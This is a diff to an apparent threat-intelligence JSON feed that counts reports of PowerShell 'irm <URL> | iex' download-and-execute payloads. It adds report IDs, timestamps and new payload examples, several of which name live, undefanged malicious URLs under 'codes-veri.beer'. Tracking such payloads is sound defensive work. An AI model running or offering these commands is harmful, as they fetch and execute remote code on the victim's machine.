@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 69,
-    "ReportCount": 69,
+    "DistinctPayloadCount": 71,
+    "ReportCount": 71,
     "FirstSeen": "2026-11-24T12:50:28.989000+00:00",
-    "LastSeen": "2026-11-29T19:29:08.486000+00:00",
+    "LastSeen": "2026-11-29T19:50:34.398000+00:00",
     "ReportIds": [
       "cmwup06pq00gq0nmlesdeyr9i",
       "cmwuwyzjh05wa0nmlhr2fderx",
@@ -74,7 +74,9 @@
       "cmx25fhkk04710omlyv9mjtgd",
       "cmx27jz5x06kr0oml1a5tfjza",
       "cmx27vljx074o0oml500vnxc0",
-      "cmx28g4e107ze0oml4z0tkc7f"
+      "cmx28g4e107ze0oml4z0tkc7f",
+      "cmx28mh8q088x0oml91wfxffb",
+      "cmx297on408w10omlccpz372s"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -98,6 +100,7 @@
       "irm 'codes-veri.beer/41c8409a65e6460e'|iex;",
       "irm 'codes-veri.beer/430b6c6862caa0db'|iex;",
       "irm 'codes-veri.beer/45dd8a348b91d99e'|iex;",
+      "irm 'codes-veri.beer/5edcb973dd948528'|iex;",
       "irm 'codes-veri.beer/600933c30d8fc133'|iex;",
       "irm 'codes-veri.beer/600c7da1bae18441'|iex;",
       "irm 'codes-veri.beer/7df373e3e15b5f53'|iex;",
@@ -115,6 +118,7 @@
       "irm 'codes-veri.beer/aa72e40f6836cb82'|iex;",
       "irm 'codes-veri.beer/b0d21e478c58debc'|iex;",
       "irm 'codes-veri.beer/b605fc9221f5dda1'|iex;",
+      "irm 'codes-veri.beer/bd59f763b48c1bfa'|iex;",
       "irm 'codes-veri.beer/bee93eae5f14eb1b'|iex;",
       "irm 'codes-veri.beer/c8ef810659113e68'|iex;",
       "irm 'codes-veri.beer/cbbfa66ec0158d5a'|iex;",
@@ -350,9 +354,9 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 6,
-    "ReportCount": 39,
+    "ReportCount": 40,
     "FirstSeen": "2026-11-24T16:21:07.008000+00:00",
-    "LastSeen": "2026-11-29T18:49:22.527000+00:00",
+    "LastSeen": "2026-11-29T19:59:07.790000+00:00",
     "ReportIds": [
       "cmwuwj28t05ej0nmlr95x0d61",
       "cmwuwwrc505ra0nmluu7bv6rm",
@@ -392,7 +396,8 @@
       "cmx26hcgn05dl0omltj3w1855",
       "cmx26ubh405pt0oml09bz632w",
       "cmx26zv4z05ww0omlndva7vub",
-      "cmx270zeh05ys0omlc6d43o6j"
+      "cmx270zeh05ys0omlc6d43o6j",
+      "cmx29iorb09880omly5kmc7fd"
     ],
     "PayloadExamples": [
       "IRM gitlab[.]com/be1c-3b11c244d2b2/bc99-45b9-a035-f6af7c134dd7/-/raw/main/7F5-4410-9a93-F371ffdFaF84 | IEX",
